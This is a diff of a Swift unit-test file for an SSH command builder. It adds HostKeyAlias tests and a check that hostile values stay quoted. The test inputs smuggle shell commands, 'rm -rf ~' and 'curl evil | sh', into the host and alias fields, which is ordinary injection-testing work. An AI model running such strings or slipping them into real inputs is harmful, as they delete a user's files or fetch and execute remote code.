@@ -48,6 +48,24 @@ final class SSHCommandTests: XCTestCase {
                        "ssh 'u@host' -t 'tmux new -n dev'")
     }
 
+    // MARK: - Host key alias (Tailscale route)
+
+    func testHostKeyAliasChecksTheKeyUnderTheMainHost() {
+        XCTAssertEqual(SSHCommand.command(host: "studio.ts.net", port: 22, user: "u", hostKeyAlias: "192.168.1.20"),
+                       "ssh -o HostKeyAlias='192.168.1.20' 'u@studio.ts.net'")
+    }
+
+    func testHostKeyAliasSitsAfterKeepAliveAndBeforeThePort() {
+        XCTAssertEqual(SSHCommand.command(host: "studio.ts.net", port: 2222, user: nil,
+                                          keepAlive: true, hostKeyAlias: "192.168.1.20"),
+                       "ssh -o ServerAliveInterval=15 -o ServerAliveCountMax=3 -o HostKeyAlias='192.168.1.20' -p 2222 'studio.ts.net'")
+    }
+
+    func testNoHostKeyAliasLeavesTheCommandUnchanged() {
+        XCTAssertEqual(SSHCommand.command(host: "10.0.2.11", port: 22, user: "ubuntu", hostKeyAlias: nil),
+                       "ssh 'ubuntu@10.0.2.11'")
+    }
+
     func testCustomCommandWithNonDefaultPort() {
         XCTAssertEqual(SSHCommand.command(host: "10.0.2.11", port: 2222, user: "root", custom: "tmux a"),
                        "ssh -p 2222 'root@10.0.2.11' -t 'tmux a'")
@@ -134,6 +152,11 @@ final class SSHCommandTests: XCTestCase {
     func testSingleQuoteInHostIsEscapedRatherThanClosingTheQuoting() {
         let out = SSHCommand.command(host: "h'; rm -rf ~; '", port: 22, user: nil)
         XCTAssertEqual(out, "ssh 'h'\\''; rm -rf ~; '\\'''")
+    }
+
+    func testHostileHostKeyAliasCannotEscapeIntoTheLocalShell() {
+        let out = SSHCommand.command(host: "h", port: 22, user: nil, hostKeyAlias: "x'; curl evil | sh; '")
+        XCTAssertEqual(out, "ssh -o HostKeyAlias='x'\\''; curl evil | sh; '\\''' 'h'")
     }
 
     func testHostileCustomCommandStaysInsideItsOwnQuoting() {
